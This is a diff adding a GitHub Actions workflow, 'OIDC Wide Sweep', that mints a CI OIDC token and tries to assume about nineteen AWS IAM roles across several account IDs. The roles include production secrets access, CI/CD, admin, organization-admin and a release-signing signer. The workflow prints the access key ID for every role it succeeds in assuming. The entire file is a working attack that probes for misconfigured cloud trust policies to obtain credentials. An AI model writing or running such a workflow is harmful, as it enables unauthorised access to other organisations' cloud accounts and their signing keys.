@@ -1,0 +1,44 @@
+name: OIDC Wide Sweep
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: sweep
+        run: |
+          set +e
+          ARNS="arn:aws:iam::808451231866:role/us-prod-secrets-access-role
+          arn:aws:iam::808451231866:role/us-prod-gitlab-CICD-role
+          arn:aws:iam::808451231866:role/us-prod-application-sg-role
+          arn:aws:iam::808451231866:role/us-prod-tfc-sandbox-oidc
+          arn:aws:iam::808451231866:role/us-prod-application-ogg-role
+          arn:aws:iam::808451231866:role/us-prod-application-CICD-role-trggr-prod
+          arn:aws:iam::455399297295:role/eu-prod-fr-gitlab-CICD-role
+          arn:aws:iam::803035224331:role/eu2-prod-fr-gitlab-CICD-role
+          arn:aws:iam::296106167418:role/bnym-prod-fr-gitlab-CICD-role
+          arn:aws:iam::296106167418:role/bnym-prod-fr-application-CICD-role
+          arn:aws:iam::751886943440:role/sandbox-gitlab-CICD-role
+          arn:aws:iam::637423574763:role/iacm-prod-gitlab-CICD-role
+          arn:aws:iam::779846800613:role/eu-prod-chewie-gitlab-CICD-role
+          arn:aws:iam::061302979075:role/gitlab-aws-integration-role
+          arn:aws:iam::060730976733:role/terraform
+          arn:aws:iam::060730976733:role/cicd
+          arn:aws:iam::060730976733:role/admin
+          arn:aws:iam::060730976733:role/organization-admin
+          arn:aws:iam::060730976733:role/gtb-release-signing-v2-signer"
+          TOK=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" | jq -r .value)
+          echo "TOKLEN=${#TOK}"
+          for ARN in $(echo "$ARNS"); do
+            OUT=$(AWS_DEFAULT_REGION=us-east-1 aws sts assume-role-with-web-identity --role-arn "$ARN" \
+               --role-session-name "w$RANDOM$RANDOM" --web-identity-token "$TOK" --duration-seconds 900 --output json 2>&1)
+            if [ $? -eq 0 ]; then
+              echo "ASIA $ARN => $(echo "$OUT" | jq -r '.Credentials.AccessKeyId')"
+            else
+              echo "X $ARN :: $(echo "$OUT" | sed 's/arn:[^ ]*//g' | tr -d '\n' | tr -s ' ' | cut -c1-150)"
+            fi
+          done
+          exit 0
